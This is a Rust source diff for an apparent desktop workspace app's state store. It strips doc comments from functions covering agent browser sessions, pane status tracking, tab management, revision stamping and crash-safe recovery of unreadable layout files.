-    /// [`mark_agent_browser_active`](Self::mark_agent_browser_active): the
-    /// `browser_automation` handler calls this when a `close` action
-    /// completes successfully, so the GUI-mode background chip /
-    /// context-bar indicator / peek overlay (which key off `is_active`)
-    /// stop presenting the session as live. The session itself is kept
-    /// (URL, cli_session_name) for a later reopen — this only flips the
-    /// liveness flag. Returns `false` when no session exists for the
-    /// workspace.
     pub fn mark_agent_browser_inactive(&self, workspace_id: &str) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
         let Some(session) = snapshot
@@ -5656,21 +4622,6 @@ impl AppStateStore {
         true
     }
 
-    /// Release a workspace's *background/detached* agent browser session
-    /// when the agent-chat run that was driving it finishes. Backs the
-    /// run-lifecycle wiring in `agent_chat.rs`'s `publish_pane_status`:
-    /// agents rarely call `browser close` themselves, so without this the
-    /// GUI-mode background chip / context-bar indicator (which key off
-    /// `is_active`) would show "LIVE" forever after the turn is long done.
-    /// Only flips the flag — and only returns `true` — when the session
-    /// exists, is currently active, AND is not surfaced (i.e. it is in
-    /// background/detached mode, not the legacy split-pane flow and not
-    /// docked in the right-panel deck). A surfaced session has its own
-    /// lifecycle (explicit user close / pane close / deck tab close) and
-    /// must be left untouched here — the user is looking at it, so it
-    /// stays live past the end of the run. The session itself
-    /// (URL, cli_session_name) is kept so a later browser action from the
-    /// agent simply re-marks it active and the chip returns.
     pub fn release_detached_agent_browser(&self, workspace_id: &str) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
         let Some(session) = snapshot
@@ -5687,7 +4638,6 @@ impl AppStateStore {
         true
     }
 
-    /// Update the current URL on the agent browser session for a workspace.
     pub fn update_agent_browser_url(
         &self,
         workspace_id: &str,
@@ -5703,7 +4653,6 @@ impl AppStateStore {
         Ok(())
     }
 
-    /// Find the workspace that contains a given pane.
     pub fn workspace_id_for_pane(&self, pane_id: &str) -> Option<String> {
         let snapshot = self.inner.lock().unwrap();
         find_workspace_id_for_pane(&snapshot.workspaces, pane_id).map(|wid| wid.0)
@@ -5795,8 +4744,6 @@ impl AppStateStore {
         Ok(())
     }
 
-    /// Mark a browser session as agent-backed so the pane connects to the
-    /// agent's existing stream instead of starting its own daemon.
     pub fn set_browser_agent_session_name(&self, browser_id: &BrowserId, session_name: String) {
         let mut snapshot = self.inner.lock().unwrap();
         if let Some(browser) = snapshot
@@ -5835,10 +4782,6 @@ impl AppStateStore {
         false
     }
 
-    /// Store an adapter capture key-value pair on a terminal session.
-    /// Called immediately when hooks fire so each pane owns its own data.
-    /// Returns whether the capture actually moved, so callers can emit only on
-    /// change — the hook endpoint re-sends the same session id on every event.
     pub fn set_terminal_adapter_capture(&self, session: &str, key: &str, value: &str) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
         if let Some(terminal) = snapshot
@@ -5854,7 +4797,6 @@ impl AppStateStore {
         false
     }
 
-    /// Get all adapter captures for a terminal session.
     pub fn get_terminal_adapter_captures(&self, session: &str) -> std::collections::HashMap<String, String> {
         let snapshot = self.inner.lock().unwrap();
         snapshot
@@ -5879,8 +4821,6 @@ impl AppStateStore {
         false
     }
 
-    /// Returns whether anything actually moved, so the caller can emit only on
-    /// change — a repeated status for an unchanged session is not news.
     pub fn update_terminal_session_status(
         &self,
         session: &str,
@@ -5905,12 +4845,6 @@ impl AppStateStore {
         false
     }
 
-    /// Set agent status for a pane. Idle removes the entry.
-    ///
-    /// A non-idle status is the one trustworthy "an agent is doing
-    /// something here" signal the backend sees, so it doubles as the
-    /// activity stamp the idle sweep reads. Idle is deliberately not
-    /// stamped — going quiet is the absence of work, not work.
     pub fn set_pane_status(&self, pane_id: &str, status: PaneStatus) {
         let mut snapshot = self.inner.lock().unwrap();
         if status == PaneStatus::Idle {
@@ -5923,12 +4857,8 @@ impl AppStateStore {
         }
     }
 
-    /// Resolve session_id to pane_id and set status. Returns true if found.
     pub fn set_pane_status_by_session(&self, session_id: &str, status: PaneStatus) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
-        // The owning workspace is captured alongside the pane during the
-        // same walk — the tree has already been searched, and re-finding
-        // the workspace by pane id afterwards would just walk it twice.
         let resolved = snapshot.workspaces.iter().find_map(|ws| {
             ws.surfaces
                 .iter()
@@ -5948,17 +4878,6 @@ impl AppStateStore {
         }
     }
 
-    /// Resolve a chat `thread_id` to its `AgentChat` pane and update the
-    /// pane status, the chat-pane analogue of
-    /// [`set_pane_status_by_session`]. The terminal resolver deliberately
-    /// skips `AgentChat` nodes (chat panes carry a `thread_id`, not a PTY
-    /// `session_id`), so chat sessions need their own thread→pane walk to
-    /// publish into the shared `pane_statuses` store the sidebar reads.
-    ///
-    /// Returns `true` only when the stored status actually changed, so the
-    /// high-frequency `content_delta` token stream can skip a redundant
-    /// frontend emit once the pane is already `Working`. `Idle` removes the
-    /// entry, mirroring the session-keyed variant.
     pub fn set_pane_status_by_thread(&self, thread_id: &str, status: PaneStatus) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
         let resolved = snapshot.workspaces.iter().find_map(|ws| {
@@ -5977,18 +4896,10 @@ impl AppStateStore {
             return false;
         }
         snapshot.pane_statuses.insert(pane_id.0, status);
-        // Stamped below the change-guard on purpose: the `content_delta`
-        // stream re-asserts `Working` for every token, and re-stamping on
-        // each one would be a write per token for no added fidelity.
         stamp_workspace_activity(&mut snapshot, &workspace_id);
         true
     }
 
-    /// Resolve a chat `thread_id` to the id of the `AgentChat` pane it is
-    /// bound to, walking every workspace surface. Returns `None` when no
-    /// pane currently carries the thread (e.g. the pane was closed). Used
-    /// by the backend auto-resume path to rebuild the workspace env
-    /// overlay for a session it is silently restarting.
     pub fn agent_chat_pane_id_for_thread(&self, thread_id: &str) -> Option<String> {
         let snapshot = self.inner.lock().unwrap();
         snapshot.workspaces.iter().find_map(|ws| {
@@ -5999,10 +4910,6 @@ impl AppStateStore {
         })
     }
 
-    /// Whether the `AgentChat` pane bound to `thread_id` currently lives in
-    /// the active workspace. Mirrors `hooks.rs`'s `is_pane_active_for_session`
-    /// so a chat turn that finishes in the workspace the user is already
-    /// looking at clears to `Idle` instead of raising a review dot.
     pub fn is_thread_pane_in_active_workspace(&self, thread_id: &str) -> bool {
         let snapshot = self.inner.lock().unwrap();
         snapshot.workspaces.iter().any(|ws| {
@@ -6014,12 +4921,10 @@ impl AppStateStore {
         })
     }
 
-    /// Where an agent notification for a terminal session should lead.
     pub fn notification_target_for_session(&self, session_id: &str) -> Option<NotificationTarget> {
         self.notification_target(|root| find_terminal_pane_id(root, session_id))
     }
 
-    /// Where an agent notification for a chat thread should lead.
     pub fn notification_target_for_thread(&self, thread_id: &str) -> Option<NotificationTarget> {
         self.notification_target(|root| find_agent_chat_pane_id(root, thread_id))
     }
@@ -6041,10 +4946,6 @@ impl AppStateStore {
         })
     }
 
-    /// Clear working/permission status for a session, returning the delta.
-    /// Only the two callers whose whole operation is this one clear use it — the rest of the
-    /// pane-status writers mutate other domains in the same breath and stay on
-    /// full snapshot emits.
     pub fn clear_transient_pane_status_by_session_delta(
         &self,
         session_id: &str,
@@ -6064,55 +4965,27 @@ impl AppStateStore {
         })
     }
 
-    /// Flag `pane_id` as monitoring on behalf of whatever agent owns it, with
-    /// an optional human reason. Returns `false` when nothing changed.
-    ///
-    /// The provider-agnostic entry point behind `codemux monitor start` and the
-    /// `monitor_start` socket command. Deliberately does not care whether the
-    /// pane is a terminal, a chat pane, or which provider drives it — the whole
-    /// point is that an agent Codemux has no event stream for can still say
-    /// "I'm still watching this".
     pub fn start_manual_monitor(&self, pane_id: &str, reason: Option<String>) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
         let previous = snapshot
             .manual_monitors
             .insert(pane_id.to_string(), reason.clone());
-        // A monitoring agent is doing real (if quiet) work, so it stamps the
-        // workspace exactly like any other non-idle status — a babysat
-        // workspace must not look stale to the idle sweep.
         if let Some(workspace_id) = find_workspace_id_for_pane(&snapshot.workspaces, pane_id) {
             stamp_workspace_activity(&mut snapshot, &workspace_id);
         }
         previous.map(|prev| prev != reason).unwrap_or(true)
     }
 
-    /// Clear `pane_id`'s manual monitoring flag. Returns `false` when it was
-    /// not set, so callers can skip a redundant emit. Idempotent.
     pub fn stop_manual_monitor(&self, pane_id: &str) -> bool {
         let mut snapshot = self.inner.lock().unwrap();
         snapshot.manual_monitors.remove(pane_id).is_some()
     }
 
-    /// `Some(reason)` when `pane_id` carries a manual monitoring flag (the
-    /// inner `Option` is the reason, absent when none was given), `None` when
-    /// it does not. Two levels of `Option` on purpose: "not monitoring" and
-    /// "monitoring, no reason given" are different answers.
     #[allow(clippy::option_option)]
     pub fn manual_monitor_reason(&self, pane_id: &str) -> Option<Option<String>> {
         self.inner.lock().unwrap().manual_monitors.get(pane_id).cloned()
     }
 
-    /// Resolve the pane a `monitor_start` / `monitor_stop` should target.
-    ///
-    /// Kept deliberately dumb, because the callers are agents reading their own
-    /// injected environment rather than users pointing at things:
-    /// 1. an explicit `pane_id` that exists wins outright;
-    /// 2. otherwise the named workspace (or the active one) hands back its
-    ///    active surface's active pane — the pane the agent is almost
-    ///    certainly running in;
-    /// 3. failing that, the workspace's first pane in tree order.
-    ///
-    /// `None` when nothing resolves at all (unknown ids, no open workspace).
     pub fn resolve_monitor_pane(
         &self,
         pane_id: Option<&str>,
@@ -6146,10 +5019,6 @@ impl AppStateStore {
         })
     }
 
-    /// Forget every manual monitoring flag for the panes in `pane_ids`.
-    /// Called when panes/workspaces close: a flag outliving its pane would
-    /// keep a dead pane id in the map forever and, worse, resurrect the badge
-    /// if the id were ever reused.
     pub fn clear_manual_monitors_for_panes(&self, pane_ids: &[String]) {
         if pane_ids.is_empty() {
             return;
@@ -6207,8 +5076,6 @@ impl AppStateStore {
 
         Ok(notification_id)
     }
-
-    // ---- Tab management ----
 
     pub fn create_tab(
         &self,
@@ -6277,7 +5144,6 @@ impl AppStateStore {
 
                 new_session_id = Some(session_id);
 
-                // Re-borrow workspace after snapshot mutation
                 let workspace = snapshot
                     .workspaces
                     .iter_mut()
@@ -6387,19 +5253,15 @@ impl AppStateStore {
 
         let tab = &workspace.tabs[tab_index];
 
-        // Collect resources to clean up
         let mut removed_sessions: Vec<SessionId> = vec![];
         let mut removed_browser_ids: Vec<BrowserId> = vec![];
         let mut removed_agent_chat_threads: Vec<(crate::agent_provider::ProviderKind, String)> =
             vec![];
 
-        // Tab-level browser ID (for dedicated browser tabs)
         if let Some(ref bid) = tab.browser_id {
             removed_browser_ids.push(bid.clone());
         }
 
-        // If terminal tab, remove its surface and collect session + browser IDs
-        // from the pane tree (browser panes are embedded in splits, not on the tab).
         let surface_index = tab.surface_id.as_ref().and_then(|surface_id| {
             workspace.surfaces.iter().position(|surface| surface.surface_id == *surface_id)
         });
@@ -6416,16 +5278,11 @@ impl AppStateStore {
             workspace.surfaces.remove(index);
         }
 
-        // If closed tab was active, activate adjacent tab (or clear if no tabs left)
         if workspace.active_tab_id == tab_id {
             if workspace.tabs.is_empty() {
                 workspace.active_tab_id = String::new();
                 workspace.active_surface_id = SurfaceId(String::new());
             } else {
-                // Select the next tab — after the removal it slid into
-                // tab_index — falling back to the previous tab when the closed
-                // tab was last. Mirrors active_id_after_removal and standard
-                // editor/browser tab behavior (was: always the previous tab).
                 let new_index = if tab_index < workspace.tabs.len() {
                     tab_index
                 } else {
@@ -6439,14 +5296,12 @@ impl AppStateStore {
             }
         }
 
-        // Remove terminal sessions from snapshot
         for session_id in &removed_sessions {
             snapshot
                 .terminal_sessions
                 .retain(|s| s.session_id != *session_id);
         }
 
-        // Remove browser sessions from snapshot
         for browser_id in &removed_browser_ids {
             snapshot
                 .browser_sessions
@@ -6478,7 +5333,6 @@ impl AppStateStore {
         if let Some(ref surface_id) = tab.surface_id {
             workspace.active_surface_id = surface_id.clone();
 
-            // Clear "review" pane statuses for panes in this tab only
             if let Some(surface) = workspace
                 .surfaces
                 .iter()
@@ -6541,9 +5395,6 @@ impl AppStateStore {
         Ok(())
     }
 
-    /// Migrate workspaces loaded from disk that predate the tab system.
-    /// Only applies to workspaces that have surfaces but no tabs (old format).
-    /// Workspaces with 0 surfaces AND 0 tabs are intentionally empty.
     pub fn migrate_tabs_if_needed(&self) {
         let mut snapshot = self.inner.lock().unwrap();
         for workspace in &mut snapshot.workspaces {
@@ -6551,8 +5402,6 @@ impl AppStateStore {
         }
     }
 
-    /// Re-resolve project_root for all workspaces using find_git_root().
-    /// Fixes old workspaces created before worktree-aware project detection.
     pub fn migrate_project_roots(&self) {
         let mut snapshot = self.inner.lock().unwrap();
         for workspace in &mut snapshot.workspaces {
@@ -6575,11 +5424,6 @@ impl AppStateStore {
         }
     }
 
-    /// Every agent-browser CLI session name that could belong to a live
-    /// workspace: the stable cwd-derived name for every workspace, plus the
-    /// `cli_session_name` of every tracked `agent_browser_sessions` entry.
-    /// Consumed by the periodic orphan sweep (issue #126) — a tracked
-    /// session survives the sweep as long as its name shows up here.
     pub fn live_agent_browser_session_names(&self) -> std::collections::HashSet<String> {
         let snapshot = self.inner.lock().unwrap();
         let mut names = std::collections::HashSet::new();
@@ -6667,34 +5511,11 @@ fn collect_browser_ids_from_tree(node: &PaneNodeSnapshot, out: &mut Vec<BrowserI
     }
 }
 
-/// Emit counter behind [`AppStateSnapshot::snapshot_revision`]. Process-wide
-/// and never reset, so a revision the renderer has already applied can only
-/// be older than one it has not.
-///
-/// "Process-wide" is the whole caveat: it starts at 0 on every launch. A
-/// renderer that outlives the backend — i.e. any web-remote browser, since the
-/// desktop webview dies with the process — keeps a `lastSeenRevision` from the
-/// PREVIOUS process, and after a restart every snapshot, delta and heartbeat
-/// carries a number below it. The revision guards then discard all of them and
-/// the page sits frozen until the new counter climbs past the old one. That is
-/// what [`instance_token`] fixes: a revision is only comparable within the
-/// instance that stamped it.
 static SNAPSHOT_REVISION: AtomicU64 = AtomicU64::new(0);
 
-/// Identifies THIS backend process, stamped alongside every revision.
-///
-/// The renderer treats a change of token as "the counter restarted": it drops
-/// its revision baseline to zero, discards any buffered deltas awaiting a
-/// revision that will never arrive, and takes the accompanying snapshot as a
-/// fresh one. An opaque value is enough — the token is only ever compared for
-/// equality, never ordered — because messages from a dead process cannot
-/// arrive after the reconnect (they rode a socket that died with it).
 fn instance_token() -> &'static str {
     static TOKEN: std::sync::OnceLock<String> = std::sync::OnceLock::new();
     TOKEN.get_or_init(|| {
-        // Start time + address entropy: unique per process without pulling in
-        // a UUID dependency, and never compared for order, so a clock that
-        // steps backwards is harmless here.
         let nanos = std::time::SystemTime::now()
             .duration_since(std::time::UNIX_EPOCH)
             .map(|d| d.as_nanos())
@@ -6704,30 +5525,14 @@ fn instance_token() -> &'static str {
     })
 }
 
-/// Consume the next revision. Only ever called while the state mutex is held
-/// (see [`AppStateStore::stamped_snapshot`] and the `*_delta` writers), so the
-/// revision order matches the order the mutations were applied in.
-///
-/// Every consumed revision MUST be emitted — as a snapshot or as a delta.
-/// The renderer treats a non-contiguous delta revision as a dropped message
-/// and resyncs, so a stamp that never reaches it costs a full snapshot fetch.
 fn next_revision() -> u64 {
     SNAPSHOT_REVISION.fetch_add(1, Ordering::Relaxed) + 1
 }
 
-/// The last revision handed out. Read-only — used by the heartbeat.
 fn current_revision() -> u64 {
     SNAPSHOT_REVISION.load(Ordering::Relaxed)
 }
 
-/// Emit the current revision counter without building a snapshot. The renderer
-/// compares it against the highest revision it applied and resyncs when it is
-/// behind, which recovers an emit that was *stamped but lost in delivery*.
-///
-/// It cannot recover a mutation that never stamped a revision: such a write
-/// leaves the counter where it was, so the heartbeat reports a number the
-/// renderer already has and nothing resyncs. Every mutation worth rendering
-/// still has to emit — as a snapshot or as a delta.
 pub fn emit_app_state_revision<R: tauri::Runtime>(app: &AppHandle<R>) {
     let payload = RevisionHeartbeat {
         revision: current_revision(),
@@ -6738,28 +5543,13 @@ pub fn emit_app_state_revision<R: tauri::Runtime>(app: &AppHandle<R>) {
     }
 }
 
-/// Ship one domain delta. The mutation that produced it already consumed the
-/// revision under the state lock — see [`AppStateStore::mutate_with_delta`].
 pub fn emit_app_state_delta<R: tauri::Runtime>(app: &AppHandle<R>, delta: RevisionedDelta) {
     if let Err(error) = app.emit(APP_STATE_DELTA_EVENT, delta) {
         eprintln!("[codemux::state] Failed to emit app state delta: {error}");
     }
-    // A delta mutated persisted state without building a snapshot, so the
-    // disk write has to be scheduled separately. Lazily: the debouncer clones
-    // the store once at flush time instead of once per delta.
     schedule_persist_current(app);
 }
 
-/// Ship the delta produced by [`AppStateStore::activate_workspace_delta`].
-///
-/// Activation used to go through [`emit_app_state`], whose full snapshot did
-/// two jobs beyond rendering: it queued the active id on the ordered
-/// selection-persistence stream and scheduled the debounced layout persist.
-/// A delta emit must keep both, or a switch made through this path would be
-/// forgotten at restart. The selection is queued with the delta's own
-/// revision so it orders correctly against any snapshot emit racing it —
-/// the same counter, the same comparison `active_workspace_persistence`
-/// already makes.
 pub fn emit_activation_delta<R: tauri::Runtime>(app: &AppHandle<R>, delta: RevisionedDelta) {
     if let AppStateDelta::ActiveWorkspace { workspace_id, .. } = &delta.delta {
         crate::active_workspace_persistence::schedule(app, workspace_id, delta.revision);
@@ -6771,10 +5561,6 @@ pub fn emit_activation_delta<R: tauri::Runtime>(app: &AppHandle<R>, delta: Revis
 
 pub fn emit_app_state<R: tauri::Runtime>(app: &AppHandle<R>) {
     let state: State<'_, AppStateStore> = app.state();
-    // The deep clone and the serialise are separate costs that scale with
-    // different things (workspace/pane count vs total payload bytes), so the
-    // Phase 0 harness reports them apart — one opaque emit number cannot say
-    // which of the two to attack.
     let snapshot_started = std::time::Instant::now();
     let snapshot = state.stamped_snapshot();
     let snapshot_ms = snapshot_started.elapsed().as_secs_f64() * 1000.0;
@@ -6803,8 +5589,6 @@ pub fn emit_app_state<R: tauri::Runtime>(app: &AppHandle<R>) {
              serialize={serialize_ms:.1}ms workspaces={workspace_count}"
         );
     }
-    // Persist asynchronously with debounce — rapid consecutive calls (e.g.
-    // swap + multiple resize events) collapse into a single disk write.
     #[cfg(test)]
     EMIT_PERSIST_TEST_HOOK.with(|hook| {
         if let Some(pause) = hook.borrow_mut().take() {
@@ -6869,9 +5653,6 @@ impl EmitDebouncer {
         }
     }
 
-    /// Stash the AppHandle (always overwriting — the latest clone is
-    /// what the worker will use) and, if no worker is in flight,
-    /// spawn one that sleeps then emits.
     fn schedule<R: tauri::Runtime>(&self, app: &AppHandle<R>) {
         {
             let app = app.clone();
@@ -6879,8 +5660,6 @@ impl EmitDebouncer {
             *guard = Some(Box::new(move || emit_app_state(&app)));
         }
 
-        // If a worker is already counting down, nothing more to do.
-        // It will pick up the latest `app` reference at flush time.
         if self.pending.swap(true, Ordering::AcqRel) {
             return;
         }
@@ -6891,11 +5670,6 @@ impl EmitDebouncer {
         std::thread::spawn(move || {
             std::thread::sleep(Duration::from_millis(EMIT_COALESCE_MS));
 
-            // Take the AppHandle and clear the pending flag while
-            // still holding the mutex. This ensures no second worker
-            // can slip through the pending.swap guard between the
-            // flag clear and the emit. Any schedule() arriving AFTER
-            // this point spawns a fresh worker for the next window.
             let emit = {
                 let mut guard = app_slot.lock().unwrap();
                 pending.store(false, Ordering::Release);
@@ -6922,28 +5696,17 @@ pub fn load_persisted_state() -> Option<AppStateSnapshot> {
     }
 }
 
-/// What startup found where the layout is saved.
 pub enum PersistedLayout {
-    /// No layout yet: a first launch.
     Missing,
     Loaded(Box<AppStateSnapshot>),
-    /// A layout exists but could not be read — a newer build's format after
-    /// a downgrade, a hand edit, disk damage. See [`open_layout`] for
-    /// how it is preserved, and [`layout_recovery_pending`].
     Unreadable {
-        /// Whether a copy was set aside where no save can replace it.
         preserved: bool,
     },
 }
 
-// Pinned by the layout owner before any writer starts. A repair can arrive
-// between any two filesystem operations during the rest of this process.
 static RECOVERY_SAVE_BASE: Mutex<Option<String>> = Mutex::new(None);
 static LAYOUT_SAVES_BLOCKED: std::sync::atomic::AtomicBool = std::sync::atomic::AtomicBool::new(false);
 
-/// A saved recovery layout remains restorable across ordinary primary saves.
-/// Pin its resource IDs at startup; deleting the copy while stopped releases
-/// them on the next boot. Older recovery-saved files use the same naming scheme.
 #[derive(Default)]
 pub(crate) struct RetainedLayouts {
     workspaces: HashMap<String, HashSet<String>>,
@@ -7032,7 +5795,6 @@ impl RetainedLayouts {
         let mut owners: HashSet<_> = self.workspaces.iter().flat_map(|(workspace, sessions)|
             sessions.iter().map(|id| (workspace.clone(), id.clone()))
         ).collect();
-        // The journal returns predecessors before their successors.
         for replacement in replacements {
             if owners.contains(&(replacement.workspace_id.clone(), replacement.old_session_id.clone())) {
                 owners.insert((replacement.workspace_id.clone(), replacement.replacement_session_id()));
@@ -7051,16 +5813,10 @@ pub(crate) fn retained_layouts() -> Arc<RetainedLayouts> {
 
 #[cfg(test)]
 thread_local! {
-    /// Test overrides for the two process-wide flags, per test thread.
     pub(crate) static TEST_RECOVERY_PENDING: std::cell::Cell<Option<bool>> = const { std::cell::Cell::new(None) };
     static TEST_SAVES_BLOCKED: std::cell::Cell<Option<bool>> = const { std::cell::Cell::new(None) };
 }
 
-/// Whether a saved layout that could not be read is still waiting to be
-/// restored or discarded at startup. A running recovery owner always saves
-/// separately, even after a backup is renamed or removed. Until restart,
-/// workspaces missing from the layout are missing, not closed: nothing tied
-/// to them (their scrollback, their synced rows) may be cleaned up.
 pub fn layout_recovery_pending() -> bool {
     #[cfg(test)]
     if let Some(pending) = TEST_RECOVERY_PENDING.with(std::cell::Cell::get) {
@@ -7069,8 +5825,6 @@ pub fn layout_recovery_pending() -> bool {
     RECOVERY_SAVE_BASE.lock().unwrap().is_some()
 }
 
-/// Whether saving the layout is paused, because an unreadable layout could
-/// not be set aside and `layout.json` still holds its only copy.
 fn layout_saves_blocked() -> bool {
     #[cfg(test)]
     if let Some(blocked) = TEST_SAVES_BLOCKED.with(std::cell::Cell::get) {
@@ -7080,8 +5834,6 @@ fn layout_saves_blocked() -> bool {
 }
 
 pub fn load_persisted_layout() -> PersistedLayout {
-    // MoveFileExW can reject replacement even during a brief read of the old
-    // destination. Serialize in-process readers with ordinary and deferred saves.
     #[cfg(windows)]
     let _read_guard = persist_debouncer().write_lock.lock().unwrap();
     let Some(path) = persisted_layout_path() else {
@@ -7102,7 +5854,6 @@ pub fn load_persisted_layout() -> PersistedLayout {
     }
 }
 
-/// Called by the layout owner before startup can open any persistent stores.
 pub(crate) fn load_persisted_state_checked() -> Result<Option<AppStateSnapshot>, String> {
     let path = persisted_layout_path().ok_or("No config directory for workspace layout")?;
     let (snapshot, base) = open_layout(&path).inspect_err(|_| {
@@ -7122,7 +5873,6 @@ fn recovery_session_path(path: &Path) -> PathBuf {
 #[derive(Serialize, Deserialize)]
 struct RecoverySnapshot<T> {
     recovery_base: String,
-    // A user can restore a repaired recovery snapshot as an ordinary layout.
     #[serde(flatten)]
     snapshot: T,
 }
@@ -7156,9 +5906,6 @@ fn read_layout<T: serde::de::DeserializeOwned>(path: &Path) -> Result<Option<(T,
     open_layout_file(path).map_err(|e| e.to_string())?.map(read_layout_file).transpose()
 }
 
-// Take the identity and bytes from the same open file, even across an external
-// rename. An identity error matters only when comparing a readable primary to
-// a recovery session; it must never quarantine an otherwise valid layout.
 fn read_primary_layout(path: &Path) -> Result<Option<(AppStateSnapshot, LayoutSource)>, String> {
     let Some(file) = open_layout_file(path).map_err(|e| e.to_string())? else { return Ok(None) };
     #[cfg(unix)]
@@ -7174,9 +5921,6 @@ fn read_primary_layout(path: &Path) -> Result<Option<(AppStateSnapshot, LayoutSo
 
 fn recovery_base(listed: &str, primary: Option<LayoutSource>) -> std::io::Result<String> {
     use sha2::{Digest, Sha256};
-    // The first backup names this recovery across later set-asides. Older
-    // releases saved a fallback at the primary path. A replacement there,
-    // even a byte-identical one, or an in-place repair takes precedence.
     let mut hash = Sha256::new();
     hash.update(listed.lines().next().unwrap_or_default().as_bytes());
     hash.update([0]);
@@ -7196,9 +5940,6 @@ fn open_layout(path: &Path) -> Result<(Option<AppStateSnapshot>, Option<String>)
         .map_err(|error| format!("Could not read layout recovery marker {}: {error}", marker.display()));
     let mut listed = read_marker()?;
     let required_marker = || read_marker()?.ok_or_else(|| "Layout recovery marker disappeared during startup".to_string());
-    // Observe the backups BEFORE reading the primary. If a concurrent restore
-    // moved the last backup, either this owner stays on the separate path or
-    // the subsequent read sees the restored primary.
     let mut pending = listed.as_ref().is_some_and(|names| backups_pending(path, names));
     let session = recovery_session_path(path);
     let (mut snapshot, primary_source) = match read_primary_layout(path) {
@@ -7218,22 +5959,15 @@ fn open_layout(path: &Path) -> Result<(Option<AppStateSnapshot>, Option<String>)
     match read_layout::<RecoverySnapshot<AppStateSnapshot>>(&session) {
         Ok(Some((mut saved, _))) if saved.recovery_base == base || primary_missing => {
             if pending && saved.recovery_base != base {
-                // Quarantining another primary (including on the previous boot)
-                // left this session as the only readable layout. Bind it to the
-                // absent primary before any reader or writer uses the new base.
                 saved.recovery_base.clone_from(&base);
                 write_layout_to(&session, &saved)?;
             }
             if !pending {
-                // Discarding the last backup adopts the session. Keep the
-                // marker until its snapshot is durable, including on retry.
                 save_layout_to(path, &saved.snapshot)?;
             }
             snapshot = Some(saved.snapshot);
         }
         Ok(Some((_, bytes))) => {
-            // The repair owns the primary. Keep the exact session bytes,
-            // including unknown fields, before another save can reuse its path.
             let aside = path.with_added_extension(format!("recovery-saved-{}.json", uuid::Uuid::now_v7()));
             write_layout_bytes(&aside, &bytes)?;
             fs::remove_file(&session).map_err(|e| format!("Could not retire saved recovery session: {e}"))?;
@@ -7254,8 +5988,6 @@ fn open_layout(path: &Path) -> Result<(Option<AppStateSnapshot>, Option<String>)
     if pending {
         Ok((snapshot, Some(base)))
     } else {
-        // The selected primary is durable. Retire the session first so a
-        // crash cannot leave it unmarked for an unrelated future recovery.
         match fs::remove_file(session) {
             Ok(()) => {}
             Err(e) if e.kind() == std::io::ErrorKind::NotFound => {}
@@ -7266,18 +5998,12 @@ fn open_layout(path: &Path) -> Result<(Option<AppStateSnapshot>, Option<String>)
     }
 }
 
-/// The marker recording that the layout at `path` was set aside.
 fn recovery_marker(path: &Path) -> PathBuf {
     let mut marker = path.as_os_str().to_owned();
     marker.push(".recovery-pending");
     PathBuf::from(marker)
 }
 
-/// Whether the layout at `path` has a set-aside copy still waiting. The
-/// marker lists every copy set aside, one name per line; recovery is over
-/// only once all of them are gone — renamed back over `layout.json` to
-/// restore one, or deleted to discard it. Anything that cannot be checked
-/// counts as still waiting: only "not found" means gone.
 #[cfg(test)]
 fn recovery_pending_at(path: &Path) -> bool {
     match fs::read_to_string(recovery_marker(path)) {
@@ -7292,21 +6018,15 @@ fn backups_pending(path: &Path, listed: &str) -> bool {
     };
     let file_name = path.file_name().map(|n| n.to_string_lossy().into_owned()).unwrap_or_default();
     listed.lines().map(str::trim).filter(|n| !n.is_empty()).any(|name| {
-        // A torn or unrecognised name cannot vouch that its copy is gone.
         !is_aside_name(&file_name, name)
             || !fs::symlink_metadata(dir.join(name)).is_err_and(|e| e.kind() == std::io::ErrorKind::NotFound)
     })
 }
 
-/// Preserve the layout at `path` as `aside`, never replacing anything
-/// already there, and durably — see [`move_no_clobber_durably`]. Where the
-/// entry cannot be moved, its bytes are copied into a new file instead.
 fn set_aside(path: &Path, aside: &Path) -> bool {
     if move_no_clobber_durably(path, aside).is_ok() {
         return true;
     }
-    // Where the entry cannot be moved, copy its bytes into a new file and
-    // move that into place the same way.
     let Some(dir) = aside.parent() else {
         return false;
     };
@@ -7323,8 +6043,6 @@ fn set_aside(path: &Path, aside: &Path) -> bool {
     move_no_clobber_durably(&copy, aside).is_ok()
 }
 
-/// Whether `name` is a set-aside name for `file_name` exactly as
-/// [`preserve_unreadable_layout`] makes them: `<file>.unreadable-<millis>-<8 hex>`.
 fn is_aside_name(file_name: &str, name: &str) -> bool {
     let Some(rest) = name.strip_prefix(file_name).and_then(|r| r.strip_prefix(".unreadable-")) else {
         return false;
@@ -7338,9 +6056,6 @@ fn is_aside_name(file_name: &str, name: &str) -> bool {
         && suffix.bytes().all(|b| b.is_ascii_hexdigit())
 }
 
-/// Add `aside_name` to the recovery marker beside `path`, keeping every
-/// copy already listed. The whole marker is rewritten in a temporary file
-/// beside it and moved into place, so it is never left half-written.
 fn add_to_recovery_marker(path: &Path, aside_name: &str) -> std::io::Result<()> {
     use std::io::Write;
     let marker = recovery_marker(path);
@@ -7349,8 +6064,6 @@ fn add_to_recovery_marker(path: &Path, aside_name: &str) -> std::io::Result<()> 
         Err(error) if error.kind() == std::io::ErrorKind::NotFound => String::new(),
         Err(error) => return Err(error),
     };
-    // Whatever an earlier write left — even a torn last line — stays on a
-    // line of its own.
     if !listed.is_empty() && !listed.ends_with('\n') {
         listed.push('\n');
     }
@@ -7360,8 +6073,6 @@ fn add_to_recovery_marker(path: &Path, aside_name: &str) -> std::io::Result<()> 
     let mut replacement = tempfile::NamedTempFile::new_in(dir)?;
     replacement.write_all(listed.as_bytes())?;
     replacement.as_file().sync_all()?;
-    // Durable before the layout is touched: a crash must not leave a set-aside
-    // copy that no marker remembers.
     publish_durably(replacement, &marker).map_err(std::io::Error::other)
 }
 
@@ -7375,9 +6086,6 @@ fn load_layout_from(path: &Path) -> PersistedLayout {
     }
 }
 
-/// Preserve an unreadable primary or session before admitting any writes.
-/// Every copy is listed in the primary layout's marker and can be restored
-/// to its primary path.
 fn preserve_unreadable_layout(source: &Path, path: &Path, error: &str) -> Result<(), String> {
     let stamp = std::time::SystemTime::now()
         .duration_since(std::time::UNIX_EPOCH)
@@ -7387,9 +6095,6 @@ fn preserve_unreadable_layout(source: &Path, path: &Path, error: &str) -> Result
     aside.push(format!(".unreadable-{stamp}-{:08x}", rand::random::<u32>()));
     let aside = PathBuf::from(aside);
